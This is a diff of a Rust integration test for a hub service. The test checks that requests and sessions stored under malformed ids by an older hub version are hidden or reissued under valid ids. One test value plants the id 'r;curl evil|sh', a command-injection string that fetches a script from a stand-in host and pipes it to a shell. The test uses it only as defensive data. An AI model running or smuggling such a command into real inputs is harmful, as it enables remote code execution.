@@ -20,6 +20,7 @@ use saarthi_proto::node::v2 as node;
 use saarthi_proto::node::v2::node_message::Body;
 use saarthi_proto::node::v2::node_service_client::NodeServiceClient;
 use saarthi_proto::node::v2::{NodeMessage, Register, SessionTranscriptRequest, hub_message};
+use sqlx::{Connection, SqliteConnection};
 use tonic::Code;
 use tonic::transport::Channel;
 
@@ -388,5 +389,57 @@ async fn what_a_node_calls_a_thing_is_one_word_or_nobody_is_told() {
     let requests = owner.requests(Default::default()).await.unwrap();
     let hers: Vec<&str> = requests.iter().filter(|r| r.session.starts_with("s_hers")).map(|r| r.id.as_str()).collect();
     assert_eq!(hers, ["0a1b"]);
+    hub.stop();
+}
+
+/// What a hub of 0.31 took by such a name: a request is told to nobody, and a session comes back under an id of the hub's when
+/// its machine tells of it, once.
+#[tokio::test(flavor = "multi_thread")]
+async fn what_an_older_hub_took_by_an_odd_name_comes_back_by_an_honest_one() {
+    let dir = tempfile::tempdir().unwrap();
+    let path = dir.path().join("hub.db");
+    the_owners(&path).await;
+    let (hub, addr) = HubProc::start(&path, "127.0.0.1:0");
+    let m = Machine::joins(&addr, &common::app(&addr)).await;
+    let (node, node_token, client_token) = (m.id.clone(), m.node_token.clone(), m.client_token.clone());
+    drop(m);
+    let session = |id: &str, own: &str, ended_ms| Told {
+        id: id.into(),
+        harness: "claude-code".into(),
+        harness_session: own.into(),
+        started_ms: 1,
+        ended_ms,
+        ..Default::default()
+    };
+    let db = Db::open(&path).await.unwrap();
+    let (odd, gone) = (session("s_1;x", "hers-1", None), session("s_2;x", "hers-2", Some(2)));
+    for s in [&odd, &gone, &session("s_ok", "hers-ok", None)] {
+        db.store_session(&node, s).await.unwrap();
+    }
+    assert!(matches!(db.delete_session(&node, "s_2;x", 3).await.unwrap(), saarthi_hub::keep::Deleted::Done));
+    for id in ["r-ok", "r-odd"] {
+        let request = saarthi_harness::wire::request(&asks(id, "s_ok"));
+        db.said(&node, "s_ok", 6, vec![Fact { body: Some(Said::Request(request)) }]).await.unwrap();
+    }
+    db.close().await;
+    let mut record = SqliteConnection::connect(&format!("sqlite:{}", path.display())).await.unwrap();
+    let was = sqlx::query("UPDATE requests SET id = 'r;curl evil|sh' WHERE id = 'r-odd'").execute(&mut record).await;
+    assert_eq!(was.unwrap().rows_affected(), 1);
+
+    let owner = common::app(&addr);
+    let open = owner.requests(Default::default()).await.unwrap();
+    let hers: Vec<&str> = open.iter().filter(|r| r.session == "s_ok").map(|r| r.id.as_str()).collect();
+    assert_eq!(hers, ["r-ok"]);
+    let mut m = Machine::links(&addr, node_token, client_token, Register::default()).await;
+    let mut ids = std::collections::BTreeSet::new();
+    for _ in 0..3 {
+        m.says(Body::Session(odd.clone())).await;
+        m.says(Body::Session(gone.clone())).await;
+        m.is_heard().await;
+        let all = owner.sessions(Default::default()).await.unwrap();
+        assert!(all.iter().all(|s| s.harness_session != "hers-2"), "deleted is deleted");
+        ids.extend(all.into_iter().filter(|s| s.harness_session == "hers-1").map(|s| s.id));
+    }
+    assert!(ids.len() == 1 && saarthi_proto::ids::is_id(ids.first().unwrap()), "{ids:?}");
     hub.stop();
 }
